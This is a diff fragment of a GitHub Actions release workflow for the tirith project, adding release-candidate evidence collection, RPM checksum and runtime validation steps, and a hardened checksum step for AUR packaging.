                 echo "ERROR: RPM must neither depend on nor suggest sudo"
                 exit 1
               fi
@@ -1603,6 +1834,18 @@ jobs:
           fi
           cp "${rpms[0]}" ./
 
+      - name: Identify candidate RPM package
+        if: github.event_name == 'workflow_dispatch'
+        id: candidate
+        run: |
+          set -euo pipefail
+          shopt -s nullglob
+          rpms=(tirith-*.rpm)
+          test "${#rpms[@]}" -eq 1
+          [[ "${rpms[0]}" == tirith-"${PACKAGE_VERSION}"-*.x86_64.rpm ]]
+          checksum=$(sha256sum -- "${rpms[0]}")
+          echo "checksum=$checksum" >> "$GITHUB_OUTPUT"
+
       - name: Upload RPM package artifact
         uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
@@ -1614,6 +1857,10 @@ jobs:
     name: RPM Runtime (${{ matrix.distro }})
     needs: build-rpm
     runs-on: ubuntu-22.04
+    outputs:
+      almalinux-8: ${{ steps.witness.outputs.almalinux-8 }}
+      amazonlinux-2023: ${{ steps.witness.outputs.amazonlinux-2023 }}
+      rocky-9: ${{ steps.witness.outputs.rocky-9 }}
     strategy:
       fail-fast: false
       matrix:
@@ -1629,7 +1876,9 @@ jobs:
             glibc: "2.34"
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
 
       - name: Download canonical Linux x64 release artifact
@@ -1652,6 +1901,7 @@ jobs:
             -C canonical-root tirith tirith-package-approval-authority
 
       - name: Install RPM, prove byte identity, and run exact behavior smoke
+        id: execute
         env:
           RUNTIME_IMAGE: ${{ matrix.image }}
           EXPECTED_GLIBC: ${{ matrix.glibc }}
@@ -1696,38 +1946,189 @@ jobs:
                 /usr/bin/tirith /usr/libexec/tirith-package-approval-authority
             '
 
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ${{ matrix.distro }}
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: *release_witness
+
   release-validation:
     name: Release Compatibility Validation
     if: always()
     needs:
+      - enforcement-check
+      - completions
+      - build
       - smoke-test
+      - native-arm-runtime
       - linux-runtime-compat
+      - npm-package-validation
       - build-deb
       - build-rpm
       - rpm-runtime-compat
+    outputs:
+      enforcement: ${{ needs.enforcement-check.result }}
+      completions: ${{ needs.completions.result }}
+      build: ${{ needs.build.result }}
+      smoke: ${{ needs.smoke-test.result }}
+      native_arm: ${{ needs.native-arm-runtime.result }}
+      linux_runtime: ${{ needs.linux-runtime-compat.result }}
+      rpm_runtime: ${{ needs.rpm-runtime-compat.result }}
+      observations: ${{ steps.legs.outputs.observations }}
     runs-on: ubuntu-22.04
     steps:
       - name: Require every build, package, and runtime gate
         env:
+          CONTRACT_RESULT: ${{ needs.enforcement-check.result }}
+          COMPLETIONS_RESULT: ${{ needs.completions.result }}
+          BUILD_RESULT: ${{ needs.build.result }}
           SMOKE_RESULT: ${{ needs.smoke-test.result }}
+          ARM_RESULT: ${{ needs.native-arm-runtime.result }}
           GNU_RUNTIME_RESULT: ${{ needs.linux-runtime-compat.result }}
+          NPM_RESULT: ${{ needs.npm-package-validation.result }}
           DEB_RESULT: ${{ needs.build-deb.result }}
           RPM_RESULT: ${{ needs.build-rpm.result }}
           RPM_RUNTIME_RESULT: ${{ needs.rpm-runtime-compat.result }}
         run: |
           set -euo pipefail
           for result in \
-            "$SMOKE_RESULT" \
-            "$GNU_RUNTIME_RESULT" \
-            "$DEB_RESULT" \
-            "$RPM_RESULT" \
-            "$RPM_RUNTIME_RESULT"; do
+            "$CONTRACT_RESULT" "$COMPLETIONS_RESULT" "$BUILD_RESULT" \
+            "$SMOKE_RESULT" "$ARM_RESULT" "$GNU_RUNTIME_RESULT" \
+            "$NPM_RESULT" "$DEB_RESULT" "$RPM_RESULT" "$RPM_RUNTIME_RESULT"; do
             if [[ "$result" != success ]]; then
               echo "ERROR: a required release-validation dependency finished as: $result"
               exit 1
             fi
           done
-          echo "All release compatibility gates passed; publication remains tag-push-only."
+
+      # Collect even after a failed dependency. Check the individual attempts
+      # here and again in qualification, which may itself be retried alone.
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
+        if: ${{ !cancelled() && github.event_name == 'workflow_dispatch' }}
+        with:
+          ref: ${{ github.sha }}
+          persist-credentials: false
+          sparse-checkout: .github/scripts/release-candidate-evidence.py
+          sparse-checkout-cone-mode: false
+
+      - name: Bind candidate build and runtime legs
+        id: legs
+        if: ${{ !cancelled() && github.event_name == 'workflow_dispatch' && steps.checkout.outcome == 'success' }}
+        env:
+          CHECKOUT_SHA: ${{ steps.checkout.outputs.commit }}
+          PRODUCERS: ${{ toJSON(needs) }}
+        run: |
+          set -euo pipefail
+          test "$CHECKOUT_SHA" = "$GITHUB_SHA"
+          python3 -IB "$GITHUB_WORKSPACE/.github/scripts/release-candidate-evidence.py" validate >> "$GITHUB_OUTPUT"
+
+  # This is the dispatch result, never an input to the tag or signing jobs.
+  candidate-qualification:
+    name: Candidate Release Qualification
+    if: always() && github.event_name == 'workflow_dispatch'
+    needs: [candidate-fuzz-gate, candidate-required-gates, release-validation, npm-package-validation, build-deb, build-rpm]
+    runs-on: ubuntu-22.04
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
+        if: ${{ !cancelled() }}
+        with:
+          ref: ${{ github.sha }}
+          persist-credentials: false
+
+      # Pin the helper before measuring the source. A missing lock must not
+      # suppress independent package observations or select a workspace script.
+      - name: Verify the checkout and extract the dispatch evidence helper
+        id: evidence_helper
+        if: ${{ !cancelled() && steps.checkout.outcome == 'success' }}
+        env:
+          CHECKOUT_SHA: ${{ steps.checkout.outputs.commit }}
+        run: |
+          set -euo pipefail
+          [[ "$GITHUB_SHA" =~ ^[0-9a-f]{40}$ && ! "$GITHUB_SHA" =~ ^0+$ ]]
+          test "$CHECKOUT_SHA" = "$GITHUB_SHA"
+          test "$GITHUB_WORKFLOW_SHA" = "$GITHUB_SHA"
+          test "$(git rev-parse HEAD)" = "$GITHUB_SHA"
+          helper=$(mktemp "$RUNNER_TEMP/release-candidate-evidence.XXXXXXXX")
+          git cat-file blob "$GITHUB_SHA:.github/scripts/release-candidate-evidence.py" > "$helper"
+          test -s "$helper"
+          echo "path=$helper" >> "$GITHUB_OUTPUT"
+
+      - name: Identify the candidate source, workflows and locks
+        id: source
+        if: ${{ !cancelled() && steps.evidence_helper.outcome == 'success' }}
+        run: |
+          set -euo pipefail
+          source_digest=$(git archive --format=tar HEAD | sha256sum)
+          checksums=$(sha256sum .github/workflows/{release,fuzz,candidate-gates}.yml Cargo.lock fuzz/Cargo.lock)
+          echo "digest=${source_digest%% *}" >> "$GITHUB_OUTPUT"
+          printf 'checksums<<END_CHECKSUMS\n%s\nEND_CHECKSUMS\n' "$checksums" >> "$GITHUB_OUTPUT"
+
+      # Read each producer directly. Runtime validation is mandatory for
+      # qualification, but does not own or suppress any package observations.
+      - name: Bind candidate package identities to this dispatch
+        id: identities
+        if: always()
+        env:
+          EVIDENCE_HELPER: ${{ steps.evidence_helper.outcome == 'success' && steps.evidence_helper.outputs.path || '' }}
+          PRODUCERS: ${{ toJSON(needs) }}
+          SOURCE_RESULT: ${{ steps.source.outcome }}
+          SOURCE_DIGEST: ${{ steps.source.outputs.digest }}
+          SOURCE_CHECKSUMS: ${{ steps.source.outputs.checksums }}
+          PERFORMANCE_REQUIRED: ${{ inputs.performance_required }}
+        run: |
+          set -euo pipefail
+          if [[ ! -f "$EVIDENCE_HELPER" || -L "$EVIDENCE_HELPER" ]]; then
+            mkdir "$RUNNER_TEMP/candidate"
+            printf '%s\n' "$PRODUCERS" > "$RUNNER_TEMP/candidate/unverified-producers.json"
+            echo "::error::candidate checkout unavailable or unverified; retained raw producer outputs only"
+            exit 1
+          fi
+          python3 -IB "$EVIDENCE_HELPER" collect
+
+      - name: Retain unsigned candidate identities
+        id: retain
+        if: always()
+        uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
+        with:
+          name: candidate-identities-${{ github.sha }}-${{ github.run_id }}-${{ github.run_attempt }}
+          path: ${{ runner.temp }}/candidate/
+          if-no-files-found: error
+          retention-days: 30
+
+      - name: Require every candidate gate
+        if: always()
+        env:
+          EVIDENCE_HELPER: ${{ steps.evidence_helper.outcome == 'success' && steps.evidence_helper.outputs.path || '' }}
+          FUZZ_RESULT: ${{ needs.candidate-fuzz-gate.result }}
+          FUZZ_OBSERVATIONS: ${{ needs.candidate-fuzz-gate.outputs.observations }}
+          REQUIRED_RESULT: ${{ needs.candidate-required-gates.result }}
+          VALIDATION_RESULT: ${{ needs.release-validation.result }}
+          RELEASE_OBSERVATIONS: ${{ needs.release-validation.outputs.observations }}
+          NPM_RESULT: ${{ needs.npm-package-validation.result }}
+          DEB_RESULT: ${{ needs.build-deb.result }}
+          RPM_RESULT: ${{ needs.build-rpm.result }}
+          IDENTITIES_RESULT: ${{ steps.identities.outcome }}
+          RETENTION_RESULT: ${{ steps.retain.outcome }}
+          RETAIN_ARTIFACT_ID: ${{ steps.retain.outputs.artifact-id }}
+          RETAIN_ARTIFACT_URL: ${{ steps.retain.outputs.artifact-url }}
+          RETAIN_ARTIFACT_DIGEST: ${{ steps.retain.outputs.artifact-digest }}
+          PERFORMANCE_REQUIRED: ${{ inputs.performance_required }}
+          GATES_ATTEMPT: ${{ needs.candidate-required-gates.outputs.run_attempt }}
+          GATES_ARTIFACT_ID: ${{ needs.candidate-required-gates.outputs.artifact_id }}
+          GATES_ARTIFACT_DIGEST: ${{ needs.candidate-required-gates.outputs.artifact_digest }}
+          GATES_ARTIFACT_RECEIPTS: ${{ needs.candidate-required-gates.outputs.artifact_receipts }}
+        run: |
+          set -euo pipefail
+          [[ -f "$EVIDENCE_HELPER" && ! -L "$EVIDENCE_HELPER" ]]
+          python3 -IB "$EVIDENCE_HELPER" require
 
   publish-chocolatey:
     name: Publish to Chocolatey
@@ -1830,17 +2231,20 @@ jobs:
         env:
           VERSION: ${{ github.ref_name }}
         run: |
+          set -euo pipefail
           VER="${VERSION#v}"
           sed -i "s/^pkgver=.*/pkgver=${VER}/" packaging/aur/PKGBUILD
           sed -i "s/^pkgrel=.*/pkgrel=1/" packaging/aur/PKGBUILD
 
-          # Compute source checksum without keeping the tarball (AUR has a blob size limit)
-          # repo-0453: --fail so an HTTP error page is never hashed as the
-          # "source archive"; validate the payload is a gzip stream.
+          # Validate the entire download and hash those same bytes, not an
+          # HTTP error page or a partial stream. Do not commit the source blob.
           URL="https://github.com/sheeki03/tirith/archive/refs/tags/${VERSION}.tar.gz"
-          SHA=$(curl -fsSL "$URL" | tee /tmp/aur-src.tar.gz | sha256sum | cut -d' ' -f1)
-          file /tmp/aur-src.tar.gz | grep -q "gzip compressed data"
-          sed -i "s/^sha256sums=.*/sha256sums=('${SHA}')/" packaging/aur/PKGBUILD
+          archive=$(mktemp "$RUNNER_TEMP/aur-src.XXXXXXXX")
+          trap 'rm -f -- "$archive"' EXIT
+          curl --proto '=https' --tlsv1.2 -fsSL "$URL" -o "$archive"
+          gzip -t "$archive"
+          SHA=$(sha256sum < "$archive")
+          sed -i "s/^sha256sums=.*/sha256sums=('${SHA%% *}')/" packaging/aur/PKGBUILD
 
       - name: Publish to AUR
         uses: KSXGitHub/github-actions-deploy-aur@084b0d9b15415bf9cdb65d44dad1efe37a354050 # v4.2.0
